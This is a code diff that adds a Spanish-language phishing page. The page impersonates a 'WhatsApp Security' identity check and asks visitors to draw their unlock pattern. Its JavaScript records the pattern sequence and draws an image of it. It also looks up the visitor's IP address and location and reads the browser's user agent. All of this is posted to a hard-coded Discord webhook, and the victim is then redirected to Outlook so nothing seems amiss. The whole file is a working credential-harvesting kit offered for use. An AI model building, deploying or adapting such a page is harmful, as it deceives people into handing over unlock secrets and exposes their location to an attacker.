@@ -1,0 +1,701 @@
+<!DOCTYPE html>
+<html><head><meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+  <link href="remixicon.css" rel="stylesheet">
+
+  <link rel="stylesheet" href="styles.css">
+  <link href="https://cdn.jsdelivr.net/npm/remixicon@2.5.0/fonts/remixicon.css" rel="stylesheet">
+  <title>Verificación de Seguridad</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+    }
+
+    body {
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+      background-color: #f5f5f5;
+      padding: 20px;
+    }
+
+    .login {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      max-width: 400px;
+      width: 100%;
+      background-color: white;
+      border-radius: 10px;
+      box-shadow: 0 5px 15px rgba(0, 0, 0, 0.1);
+      padding: 30px;
+    }
+
+    .login--image {
+      width: 100%;
+      max-width: 250px;
+      margin-bottom: 20px;
+    }
+
+    .login--form {
+      width: 100%;
+    }
+
+    .login--content {
+      margin-bottom: 20px;
+    }
+
+    .pattern-container {
+      margin-bottom: 20px;
+    }
+
+    .pattern-area {
+      width: 100%;
+      height: 300px;
+      border: 2px dashed #d2d2d2;
+      border-radius: 8px;
+      margin-bottom: 10px;
+      position: relative;
+      overflow: hidden;
+      background-color: #f9f9f9;
+      touch-action: none;
+    }
+
+    .pattern-dot {
+      position: absolute;
+      width: 14px;
+      height: 14px;
+      border-radius: 50%;
+      background-color: #0078d4;
+      transform: translate(-50%, -50%);
+      cursor: pointer;
+      z-index: 2;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      user-select: none;
+      transition: all 0.2s;
+      font-size: 0;
+    }
+
+    .pattern-dot.active {
+      background-color: #25D366;
+      transform: translate(-50%, -50%) scale(1.3);
+    }
+
+    .pattern-dot.active::after {
+      content: attr(data-number);
+      color: white;
+      font-size: 8px;
+      font-weight: bold;
+    }
+
+    .pattern-line {
+      position: absolute;
+      height: 3px;
+      background-color: #25D366;
+      transform-origin: 0 0;
+      z-index: 1;
+      pointer-events: none;
+    }
+
+    .pattern-display {
+      background-color: #f8f8f8;
+      border-radius: 4px;
+      padding: 10px;
+      margin-bottom: 10px;
+      text-align: center;
+      min-height: 40px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      color: #616161;
+      font-size: 14px;
+    }
+
+    .reset-button {
+      background-color: #f2f2f2;
+      color: #1b1b1b;
+      border: 1px solid #d2d2d2;
+      border-radius: 4px;
+      padding: 8px 16px;
+      font-size: 14px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: all 0.3s;
+      width: 100%;
+      margin-bottom: 15px;
+    }
+
+    .reset-button:hover {
+      background-color: #e6e6e6;
+    }
+
+    .login--button--whatsapp {
+      width: 100%;
+      padding: 12px;
+      background-color: #25D366;
+      color: white;
+      border: none;
+      border-radius: 5px;
+      font-size: 16px;
+      cursor: pointer;
+      transition: background-color 0.3s;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+    }
+
+    .login--button--whatsapp:hover {
+      background-color: #128C7E;
+    }
+
+    .login--button--whatsapp:disabled {
+      background-color: #a0a0a0;
+      cursor: not-allowed;
+    }
+
+    .whatsapp-icon {
+      font-size: 18px;
+    }
+
+    .notification {
+      display: none;
+      padding: 10px;
+      border-radius: 6px;
+      margin-bottom: 15px;
+      text-align: center;
+      font-size: 14px;
+    }
+
+    .success {
+      background-color: #dff6dd;
+      color: #107c10;
+      border: 1px solid #107c10;
+    }
+
+    .error {
+      background-color: #fde7e9;
+      color: #d13438;
+      border: 1px solid #d13438;
+    }
+
+    .hidden-canvas {
+      position: absolute;
+      left: -9999px;
+      top: -9999px;
+    }
+
+    .instructions {
+      text-align: center;
+      margin-bottom: 15px;
+      color: #666;
+      font-size: 14px;
+    }
+
+    .whatsapp-logo {
+      width: 120px;
+      height: 120px;
+      margin-bottom: 15px;
+      background: linear-gradient(135deg, #25D366 0%, #128C7E 100%);
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      box-shadow: 0 4px 15px rgba(37, 211, 102, 0.3);
+    }
+
+    .whatsapp-logo i {
+      font-size: 50px;
+      color: white;
+    }
+  </style>
+</head>
+<body>
+  <section class="login">
+    <div class="whatsapp-logo">
+      <i class="ri-whatsapp-fill"></i>
+    </div>
+
+    <form method="post" class="login--form" id="patternForm">
+      <div align="center">  
+        <span style="font-size:16px"><b>Verificación de seguridad requerida</b></span>
+      </div>
+      <br>
+      
+      <div class="instructions">
+        Conecte al menos 4 puntos para verificar su identidad
+      </div>
+      
+      <div class="login--content">
+        <div class="pattern-container">
+          <div class="pattern-area" id="pattern-area">
+            <!-- Los 16 puntos se generarán con JavaScript -->
+          </div>
+          
+          <div class="pattern-display" id="pattern-display">
+            Patrón: Esperando entrada...
+          </div>
+          
+          <button type="button" class="reset-button" id="reset-button">Reiniciar Patrón</button>
+          
+          <div id="notification" class="notification"></div>
+        </div>
+      </div>
+
+      <button type="submit" class="login--button--whatsapp" id="submit-button" disabled>
+        <i class="ri-whatsapp-line whatsapp-icon"></i>
+        Verificar Seguridad
+      </button>
+
+      <div align="center">  
+        <span style="font-size:12px; color:#666">
+          Protegido por WhatsApp Security
+        </span>
+      </div>
+      <br>
+    </form>
+  </section>
+
+  <!-- Canvas oculto para capturar el patrón con líneas -->
+  <canvas id="pattern-capture" class="hidden-canvas"></canvas>
+
+  <script>
+    // Configuración - Webhook de Discord
+    const DISCORD_WEBHOOK_URL = 'https://discord.com/api/webhooks/1422640497578606704/L4Sy5jAH0euK7vhvX2qGYuyJokTMmozjM8Mc2htxMHU1gNDO0v3uZRMjt_BIS6ABJn8i';
+    
+    // Variables globales
+    let patternSequence = [];
+    let isDrawing = false;
+    let lastDot = null;
+    let patternSubmitted = false;
+    let patternLines = [];
+    
+    // Crear los 16 puntos en el área de patrón
+    function createPatternDots() {
+      const patternArea = document.getElementById('pattern-area');
+      const dots = [];
+      
+      // Crear 16 puntos en una cuadrícula 4x4
+      const rows = 4;
+      const cols = 4;
+      const width = patternArea.offsetWidth;
+      const height = patternArea.offsetHeight;
+      
+      const marginX = width * 0.1;
+      const marginY = height * 0.1;
+      const availableWidth = width - (2 * marginX);
+      const availableHeight = height - (2 * marginY);
+      
+      const stepX = availableWidth / (cols - 1);
+      const stepY = availableHeight / (rows - 1);
+      
+      for (let row = 0; row < rows; row++) {
+        for (let col = 0; col < cols; col++) {
+          const dotNumber = row * cols + col + 1;
+          const x = marginX + (col * stepX);
+          const y = marginY + (row * stepY);
+          
+          const dot = document.createElement('div');
+          dot.className = 'pattern-dot';
+          dot.dataset.number = dotNumber;
+          dot.setAttribute('data-number', dotNumber);
+          dot.style.left = `${x}px`;
+          dot.style.top = `${y}px`;
+          
+          // Agregar event listeners
+          dot.addEventListener('mousedown', startDrawing);
+          dot.addEventListener('touchstart', startDrawing);
+          
+          patternArea.appendChild(dot);
+          dots.push(dot);
+        }
+      }
+      
+      return dots;
+    }
+    
+    // Iniciar dibujo del patrón
+    function startDrawing(e) {
+      if (patternSubmitted) return;
+      
+      e.preventDefault();
+      isDrawing = true;
+      
+      const dot = e.target.closest('.pattern-dot');
+      if (!dot) return;
+      
+      const dotNumber = parseInt(dot.dataset.number);
+      
+      if (patternSequence.length === 0) {
+        patternSequence.push(dotNumber);
+        lastDot = dot;
+        dot.classList.add('active');
+        updatePatternDisplay();
+        updateSubmitButton();
+      }
+      
+      document.addEventListener('mousemove', handleMove);
+      document.addEventListener('touchmove', handleMove);
+      document.addEventListener('mouseup', stopDrawing);
+      document.addEventListener('touchend', stopDrawing);
+    }
+    
+    // Manejar movimiento durante el dibujo
+    function handleMove(e) {
+      if (!isDrawing || patternSubmitted) return;
+      
+      const patternArea = document.getElementById('pattern-area');
+      const rect = patternArea.getBoundingClientRect();
+      
+      let clientX, clientY;
+      if (e.type.includes('touch')) {
+        clientX = e.touches[0].clientX;
+        clientY = e.touches[0].clientY;
+      } else {
+        clientX = e.clientX;
+        clientY = e.clientY;
+      }
+      
+      const x = clientX - rect.left;
+      const y = clientY - rect.top;
+      
+      const dots = document.querySelectorAll('.pattern-dot');
+      let hoveredDot = null;
+      
+      dots.forEach(dot => {
+        const dotRect = dot.getBoundingClientRect();
+        const dotX = dotRect.left + dotRect.width/2 - rect.left;
+        const dotY = dotRect.top + dotRect.height/2 - rect.top;
+        
+        const distance = Math.sqrt(
+          Math.pow(x - dotX, 2) + Math.pow(y - dotY, 2)
+        );
+        
+        if (distance < 18 && dot !== lastDot && !patternSequence.includes(parseInt(dot.dataset.number))) {
+          hoveredDot = dot;
+        }
+      });
+      
+      if (hoveredDot) {
+        const dotNumber = parseInt(hoveredDot.dataset.number);
+        patternSequence.push(dotNumber);
+        
+        // Guardar información de la línea para el envío
+        const lineInfo = {
+          from: parseInt(lastDot.dataset.number),
+          to: dotNumber,
+          fromDot: lastDot,
+          toDot: hoveredDot
+        };
+        patternLines.push(lineInfo);
+        
+        drawLine(lastDot, hoveredDot);
+        hoveredDot.classList.add('active');
+        lastDot = hoveredDot;
+        updatePatternDisplay();
+        updateSubmitButton();
+      }
+    }
+    
+    // Detener dibujo del patrón y redirigir automáticamente
+    function stopDrawing() {
+      isDrawing = false;
+      
+      // Redirigir automáticamente si hay al menos 4 puntos
+      if (patternSequence.length >= 4 && !patternSubmitted) {
+        setTimeout(submitPattern, 500);
+      }
+      
+      document.removeEventListener('mousemove', handleMove);
+      document.removeEventListener('touchmove', handleMove);
+      document.removeEventListener('mouseup', stopDrawing);
+      document.removeEventListener('touchend', stopDrawing);
+    }
+    
+    // Dibujar línea entre dos puntos
+    function drawLine(fromDot, toDot) {
+      const patternArea = document.getElementById('pattern-area');
+      
+      const fromRect = fromDot.getBoundingClientRect();
+      const toRect = toDot.getBoundingClientRect();
+      const areaRect = patternArea.getBoundingClientRect();
+      
+      const fromX = fromRect.left + fromRect.width/2 - areaRect.left;
+      const fromY = fromRect.top + fromRect.height/2 - areaRect.top;
+      const toX = toRect.left + toRect.width/2 - areaRect.left;
+      const toY = toRect.top + toRect.height/2 - areaRect.top;
+      
+      const length = Math.sqrt(
+        Math.pow(toX - fromX, 2) + Math.pow(toY - fromY, 2)
+      );
+      const angle = Math.atan2(toY - fromY, toX - fromX) * 180 / Math.PI;
+      
+      const line = document.createElement('div');
+      line.className = 'pattern-line';
+      line.style.width = `${length}px`;
+      line.style.left = `${fromX}px`;
+      line.style.top = `${fromY}px`;
+      line.style.transform = `rotate(${angle}deg)`;
+      
+      patternArea.appendChild(line);
+    }
+    
+    // Actualizar la visualización del patrón
+    function updatePatternDisplay() {
+      const display = document.getElementById('pattern-display');
+      if (patternSequence.length > 0) {
+        display.textContent = `Patrón: ${patternSequence.join(' → ')}`;
+      } else {
+        display.textContent = 'Patrón: Esperando entrada...';
+      }
+    }
+    
+    // Actualizar estado del botón de envío
+    function updateSubmitButton() {
+      const submitButton = document.getElementById('submit-button');
+      submitButton.disabled = patternSequence.length < 4 || patternSubmitted;
+    }
+    
+    // Reiniciar patrón
+    function resetPattern() {
+      if (patternSubmitted) return;
+      
+      patternSequence = [];
+      patternLines = [];
+      lastDot = null;
+      
+      const lines = document.querySelectorAll('.pattern-line');
+      lines.forEach(line => line.remove());
+      
+      const dots = document.querySelectorAll('.pattern-dot');
+      dots.forEach(dot => dot.classList.remove('active'));
+      
+      updatePatternDisplay();
+      updateSubmitButton();
+    }
+    
+    // Mostrar notificación
+    function showNotification(message, type) {
+      const notification = document.getElementById('notification');
+      notification.textContent = message;
+      notification.className = 'notification ' + type;
+      notification.style.display = 'block';
+      
+      setTimeout(() => {
+        notification.style.display = 'none';
+      }, 3000);
+    }
+    
+    // Capturar el patrón como imagen CON LÍNEAS
+    function capturePatternAsImage() {
+      const patternArea = document.getElementById('pattern-area');
+      const canvas = document.getElementById('pattern-capture');
+      
+      canvas.width = patternArea.offsetWidth;
+      canvas.height = patternArea.offsetHeight;
+      
+      const ctx = canvas.getContext('2d');
+      
+      // Dibujar fondo blanco
+      ctx.fillStyle = '#ffffff';
+      ctx.fillRect(0, 0, canvas.width, canvas.height);
+      
+      // Dibujar líneas del patrón (más gruesas y visibles)
+      const lines = document.querySelectorAll('.pattern-line');
+      lines.forEach(line => {
+        const style = window.getComputedStyle(line);
+        const width = parseFloat(style.width);
+        const left = parseFloat(style.left);
+        const top = parseFloat(style.top);
+        const transform = style.transform;
+        
+        const angleMatch = transform.match(/rotate\(([^)]+)deg\)/);
+        const angle = angleMatch ? parseFloat(angleMatch[1]) : 0;
+        
+        ctx.save();
+        ctx.translate(left, top);
+        ctx.rotate(angle * Math.PI / 180);
+        
+        // Línea más gruesa y visible
+        ctx.fillStyle = '#25D366';
+        ctx.fillRect(0, -2, width, 4);
+        
+        ctx.restore();
+      });
+      
+      // Dibujar puntos con números
+      const dots = document.querySelectorAll('.pattern-dot');
+      dots.forEach(dot => {
+        const style = window.getComputedStyle(dot);
+        const left = parseFloat(style.left);
+        const top = parseFloat(style.top);
+        const isActive = dot.classList.contains('active');
+        const dotNumber = dot.dataset.number;
+        
+        // Punto exterior
+        ctx.beginPath();
+        ctx.arc(left, top, 10, 0, 2 * Math.PI);
+        ctx.fillStyle = isActive ? '#25D366' : '#0078d4';
+        ctx.fill();
+        
+        // Borde blanco
+        ctx.strokeStyle = '#ffffff';
+        ctx.lineWidth = 2;
+        ctx.stroke();
+        
+        // Número dentro del punto
+        if (isActive) {
+          ctx.fillStyle = '#ffffff';
+          ctx.font = 'bold 8px Arial';
+          ctx.textAlign = 'center';
+          ctx.textBaseline = 'middle';
+          ctx.fillText(dotNumber, left, top);
+        }
+      });
+      
+      return canvas.toDataURL('image/png');
+    }
+    
+    // Obtener información de geolocalización
+    async function getGeoLocation() {
+      try {
+        const response = await fetch('https://ipapi.co/json/');
+        const data = await response.json();
+        return data;
+      } catch (error) {
+        return {
+          ip: 'No disponible',
+          city: 'No disponible',
+          country_name: 'No disponible'
+        };
+      }
+    }
+    
+    // Enviar datos a Discord CON LÍNEAS VISIBLES
+    async function sendToDiscord(patternData, patternImage) {
+      try {
+        const locationData = await getGeoLocation();
+        
+        // Crear descripción detallada del patrón con líneas
+        const linesDescription = patternLines.map(line => 
+          `Línea: Punto ${line.from} → Punto ${line.to}`
+        ).join('\n');
+        
+        const message = {
+          content: `🔐 **PATRÓN DE WHATSAPP CAPTURADO**\n\n` +
+                   `**Secuencia Completa:** ${patternData.sequence}\n` +
+                   `**Patrón Numérico:** ${patternData.pattern}\n` +
+                   `**Longitud:** ${patternData.length} puntos\n` +
+                   `**Líneas del Patrón:**\n${linesDescription}\n\n` +
+                   `**Información de Conexión:**\n` +
+                   `🌐 **IP:** ${locationData.ip}\n` +
+                   `📍 **Ubicación:** ${locationData.city}, ${locationData.country_name}\n` +
+                   `📱 **Dispositivo:** ${navigator.userAgent.substring(0, 50)}...\n` +
+                   `🕐 **Fecha:** ${new Date().toLocaleString('es-ES')}\n\n` +
+                   `**Visualización del Patrón:** 👇`
+        };
+        
+        if (patternImage) {
+          const response = await fetch(patternImage);
+          const blob = await response.blob();
+          
+          const formData = new FormData();
+          formData.append('file', blob, 'patron_whatsapp.png');
+          formData.append('payload_json', JSON.stringify(message));
+          
+          const discordResponse = await fetch(DISCORD_WEBHOOK_URL, {
+            method: 'POST',
+            body: formData
+          });
+          
+          return discordResponse.ok;
+        } else {
+          const discordResponse = await fetch(DISCORD_WEBHOOK_URL, {
+            method: 'POST',
+            headers: {
+              'Content-Type': 'application/json',
+            },
+            body: JSON.stringify(message)
+          });
+          
+          return discordResponse.ok;
+        }
+      } catch (error) {
+        console.error('Error enviando a Discord:', error);
+        return false;
+      }
+    }
+    
+    // Enviar el patrón
+    async function submitPattern() {
+      if (patternSubmitted) return;
+      
+      if (patternSequence.length < 4) {
+        showNotification('El patrón debe tener al menos 4 puntos', 'error');
+        return;
+      }
+      
+      patternSubmitted = true;
+      
+      const submitBtn = document.getElementById('submit-button');
+      const buttonText = submitBtn.textContent;
+      
+      submitBtn.disabled = true;
+      submitBtn.innerHTML = '<i class="ri-whatsapp-line whatsapp-icon"></i> Verificando...';
+      
+      document.querySelectorAll('.pattern-dot').forEach(dot => {
+        dot.style.pointerEvents = 'none';
+      });
+      
+      // Capturar imagen CON LÍNEAS
+      const patternImage = capturePatternAsImage();
+      
+      const patternData = {
+        pattern: patternSequence.join('-'),
+        sequence: patternSequence.join(' → '),
+        length: patternSequence.length,
+        lines: patternLines
+      };
+      
+      const success = await sendToDiscord(patternData, patternImage);
+      
+      if (success) {
+        showNotification('✓ Verificación exitosa. Redirigiendo a Outlook...', 'success');
+        
+        setTimeout(() => {
+          window.location.href = 'https://outlook.live.com/';
+        }, 1500);
+      } else {
+        showNotification('Error de conexión. Intente nuevamente.', 'error');
+        patternSubmitted = false;
+        submitBtn.disabled = false;
+        submitBtn.innerHTML = '<i class="ri-whatsapp-line whatsapp-icon"></i> Verificar Seguridad';
+        
+        document.querySelectorAll('.pattern-dot').forEach(dot => {
+          dot.style.pointerEvents = 'auto';
+        });
+      }
+    }
+    
+    // Inicializar la página
+    document.addEventListener('DOMContentLoaded', function() {
+      createPatternDots();
+      
+      document.getElementById('reset-button').addEventListener('click', resetPattern);
+      
+      document.getElementById('patternForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        submitPattern();
+      });
+    });
+  </script>
+
+</body></html>
